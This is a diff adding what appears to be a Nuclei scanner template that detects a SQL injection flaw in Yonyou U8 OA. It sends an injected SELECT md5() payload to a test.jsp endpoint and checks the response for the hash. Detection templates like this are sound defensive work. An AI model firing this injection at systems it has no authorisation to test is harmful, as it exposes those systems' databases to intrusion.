@@ -1,0 +1,23 @@
+id: yonyou-u8-oa-sqli
+info:
+  name: Yonyou U8 - SQL Injection
+  severity: critical
+  tags:
+  - yonyou
+  - oa
+  - sqli
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/yyoa/common/js/menu/test.jsp?doType=101&S1=(SELECT%20md5({{num}}))'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5({{num}})}}'
+  - type: status
+    status:
+    - 200
